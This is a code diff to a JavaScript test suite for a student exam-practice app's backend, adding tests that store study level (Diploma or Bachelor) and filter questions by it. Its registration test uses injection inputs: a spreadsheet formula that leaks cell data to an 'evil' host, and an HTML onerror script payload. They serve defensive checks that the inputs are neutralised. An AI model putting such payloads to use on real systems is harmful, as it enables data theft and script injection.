@@ -36,15 +36,18 @@ ok('2FA code is one-time', !call({type:'verifyCode', email:SUPER, code:'000000'}
 sent.length = 0;
 
 ok('register without accepting terms rejected (QA F-02)', !call({type:'registerUser', email:'Student@Gmail.com'}).success);
-r = call({type:'registerUser', acceptTerms:'yes', termsVersion:'3.48', email:'Student@Gmail.com', ip:'=IMAGE("https://evil/?"&A2)', location:'<img src=x onerror=alert(1)>', referralCode:'admi1111'});
+ok('registration requires a Diploma/Bachelor program', !call({type:'registerUser', acceptTerms:'yes', email:'Student@Gmail.com'}).success);
+r = call({type:'registerUser', acceptTerms:'yes', termsVersion:'3.48', email:'Student@Gmail.com', ip:'=IMAGE("https://evil/?"&A2)', location:'<img src=x onerror=alert(1)>', referralCode:'admi1111', studyLevel:'diploma'});
 ok('register ok', r.success, r);
 const pend = book.PendingRequests.rows[1];
 ok('pending email normalised', pend[1]==='student@gmail.com', pend);
+ok('selected study level recorded on pending request', pend[7] === 'Diploma', pend);
 ok('formula injection neutralised', String(pend[2]).startsWith('=IMAGE'), pend[2]);
 ok('terms acceptance recorded', /^Yes · v3\.48 · \d{4}-/.test(String(pend[6])), pend[6]);
-ok('duplicate register (case variant) blocked', !call({type:'registerUser', acceptTerms:'yes', email:'STUDENT@gmail.com'}).success);
+ok('duplicate register (case variant) blocked', !call({type:'registerUser', acceptTerms:'yes', email:'STUDENT@gmail.com', studyLevel:'diploma'}).success);
 r = call({type:'approveUser', email:'admin@cprecnepal.org.np', token:adminTok, targetEmail:'student@gmail.com'});
 ok('approve ok + mail sent', r.success && sent.length===1, r);
+ok('approved account inherits the requested study level', book.EmailVerifications.rows.find(x=>x[0]==='student@gmail.com')[22] === 'Diploma');
 ok('approval mail has signature', sent[0].o.htmlBody.includes('Warm Regards') && sent[0].plain.includes('Support Team'));
 ok('referral credited at approval', Number(book.EmailVerifications.rows[1][19])===1, book.EmailVerifications.rows[1]);
 const code = String(book.EmailVerifications.rows.find(x=>x[0]==='student@gmail.com')[1]);
@@ -67,11 +70,14 @@ ok('updateProfile ok', r.success, r);
 const urow = book.EmailVerifications.rows.find(x=>x[0]==='student@gmail.com');
 ok('name stored as text', urow[10]==='=HYPERLINK("x")', urow[10]);
 ok('phone keeps leading zero', urow[16]==='0981234567', urow[16]);
-r = call({type:'verifyCode', email:'student@gmail.com', code:'abc12345', method:'password'});
-ok('student password login works (no 2FA for non-admins)', r.success && r.role==='User', r);
+ok('wrong program section cannot sign into this account', !call({type:'verifyCode', email:'student@gmail.com', code:'abc12345', method:'password', studyLevel:'bachelor'}).success);
+r = call({type:'verifyCode', email:'student@gmail.com', code:'abc12345', method:'password', studyLevel:'diploma'});
+ok('student password login works (no 2FA for non-admins)', r.success && r.role==='User' && r.studyLevel === 'Diploma', r);
 const stuTok2 = r.token;
 ok('old token invalid after new login', !call({type:'getProfile', email:'student@gmail.com', token:stuTok}).success);
-ok('getProfile ok', call({type:'getProfile', email:'Student@gmail.com', token:stuTok2}).success);
+r = call({type:'getProfile', email:'Student@gmail.com', token:stuTok2});
+ok('getProfile ok', r.success);
+ok('getProfile exposes the saved study level', r.profile.studyLevel === 'Diploma', r.profile);
 
 ok('saveScore without token rejected', !call({type:'saveScore', email:'student@gmail.com', score:'5', total:'5', percentage:'100'}).success);
 ok('saveScore with token ok', call({type:'saveScore', email:'student@gmail.com', token:stuTok2, subject:'Pharmacy', score:'4', total:'5', percentage:'80'}).success);
@@ -121,8 +127,14 @@ ok('getMCQs anonymous rejected', !call({type:'getMCQs'}).success);
 ok('addMCQ audited with snapshot', (() => { const a = book.AuditLog.rows.filter(x => x[2]==='addMCQ').pop(); return a && a[3]==='1' && JSON.parse(a[4]).question==='-ve charge carrier?'; })());
 r = call({type:'getMCQs', email:'student@gmail.com', token:stuTok2});
 ok('MCQ text with leading - + = preserved', r.mcqs.length===1 && r.mcqs[0].q==='-ve charge carrier?' && r.mcqs[0].options.join('|')==='+1|-1|0|=2', r.mcqs);
+call({type:'addMCQ', email:SUPER, token:adminTok, subject:'Pharmacy', college:'Dip Set', qnumber:'2', question:'Diploma-only item', optionA:'A', optionB:'B', optionC:'C', optionD:'D', answer:'A', programLevel:'diploma'});
+call({type:'addMCQ', email:SUPER, token:adminTok, subject:'Pharmacy', college:'Bach Set', qnumber:'3', question:'Bachelor-only item', optionA:'A', optionB:'B', optionC:'C', optionD:'D', answer:'A', programLevel:'bachelor'});
+r = call({type:'getMCQs', email:'student@gmail.com', token:stuTok2});
+ok('tagged questions are filtered to the account program while shared questions stay visible', r.mcqs.some(q=>q.q==='-ve charge carrier?') && r.mcqs.some(q=>q.q==='Diploma-only item') && !r.mcqs.some(q=>q.q==='Bachelor-only item'), r.mcqs.map(q=>q.q));
 ok('deleteMCQ ok', call({type:'deleteMCQ', email:'admin@cprecnepal.org.np', token:adminTok, qnumber:'1'}).success);
 ok('deleteMCQ audited with full row snapshot', (() => { const a = book.AuditLog.rows.filter(x => x[2]==='deleteMCQ').pop(); const j = a && JSON.parse(a[4]); return j && j.Question==='-ve charge carrier?' && j.OptionD==='=2' && a[1]===SUPER; })());
+call({type:'deleteMCQ', email:SUPER, token:adminTok, qnumber:'2'});
+call({type:'deleteMCQ', email:SUPER, token:adminTok, qnumber:'3'});
 ok('student cannot deleteMCQ (TC-RBAC-04)', !call({type:'deleteMCQ', email:'student@gmail.com', token:stuTok2, qnumber:'1'}).success);
 
 clearCache();
@@ -181,7 +193,7 @@ ok('recent logs kept', book.UserActivity.rows.some(r => r[1]==='new@x.com'));
 
 // self-service: fresh user registered via a referral
 clearCache();
-call({type:'registerUser', acceptTerms:'yes', email:'del@gmail.com', referralCode:'ADMI1111'});
+call({type:'registerUser', acceptTerms:'yes', email:'del@gmail.com', referralCode:'ADMI1111', studyLevel:'bachelor'});
 call({type:'approveUser', email:SUPER, token:adminTok, targetEmail:'del@gmail.com'});
 const refBefore = Number(rowOf(SUPER)[19]);
 const delTok = call({type:'verifyCode', email:'del@gmail.com', code:String(rowOf('del@gmail.com')[1])}).token;
@@ -234,7 +246,7 @@ call({type:'verifyCode', email:'staff@cprecnepal.org.np', code:'staffpw2', metho
 ok('TOTP code cannot be replayed', !call({type:'verifyCode', email:'staff@cprecnepal.org.np', code:tcode}).success);
 ok('TOTP disable needs a valid code', !call({type:'totpDisable', email:'staff@cprecnepal.org.np', token:r.token, code:'000000'}).success);
 
-ok('diagnose reports version', call({type:'diagnose'}).version === '3.89');
+ok('diagnose reports version', call({type:'diagnose'}).version === '3.90');
 ok('unknown type handled', call({type:'nope'}).message==='Invalid Request');
 // ---- v3.51: hashed passwords, session expiry, diagnose, upload scan ----
 {
@@ -617,13 +629,16 @@ ok('unknown type handled', call({type:'nope'}).message==='Invalid Request');
   ok('google: first sign-in fills the name from Google', r.fullName === 'Gita Sharma' && rowOf('gita@gmail.com')[10] === 'Gita Sharma');
   ok('google: session works for the app', call({ type: 'getProfile', email: 'gita@gmail.com', token: r.token }).success);
   ok('google: sign-in logged as "Login (Google)"', book.UserActivity.rows.some(x => x[1] === 'gita@gmail.com' && x[2] === 'Login (Google)'));
-  ok('google: the same Google token cannot be used twice', !G('ok', gc).success);
-  ok('google: a name the student set is kept', G('ok2', claim('gita@gmail.com', { name: 'Someone Else' })).fullName === 'Gita Sharma');
+ok('google: the same Google token cannot be used twice', !G('ok', gc).success);
+ok('google: first login stores the selected program', rowOf('gita@gmail.com')[22] === 'Bachelor');
+ok('google: a different program section cannot enter the account', !G('wrong-level', claim('gita@gmail.com'), { studyLevel: 'diploma' }).success);
+ok('google: a name the student set is kept', G('ok2', claim('gita@gmail.com', { name: 'Someone Else' })).fullName === 'Gita Sharma');
   r = G('new1', claim('newbie@gmail.com'), { register: '1', termsVersion: '3.85', referralCode: 'gita1234' });
   const gp = book.PendingRequests.rows.find(x => x[1] === 'newbie@gmail.com');
   ok('google: unknown email goes straight on to a pending access request (no second step, no session)', r.success && r.requested && !r.token && r.email === 'newbie@gmail.com' && gp && gp[4] === 'Pending' && /Google/.test(gp[3]), r);
   ok('google: consent recorded ("continued with Google", version, time) and referral kept', /^Yes · v3\.85 · \d{4}-.* · continued with Google$/.test(gp[6]) && gp[5] === 'GITA1234', gp);
-  ok('google: only one request per email', book.PendingRequests.rows.filter(x => x[1] === 'newbie@gmail.com').length === 1);
+  ok('google: selected program is saved on pending request', gp[7] === 'Bachelor', gp);
+ok('google: only one request per email', book.PendingRequests.rows.filter(x => x[1] === 'newbie@gmail.com').length === 1);
   G('new2', claim('boxed@gmail.com'), { register: '1', acceptTerms: 'yes', termsVersion: '3.85' });
   ok('google: from the Register form the ticked box is recorded', / · ticked box$/.test(book.PendingRequests.rows.find(x => x[1] === 'boxed@gmail.com')[6]));
   r = G('new4', claim('newbie@gmail.com'));
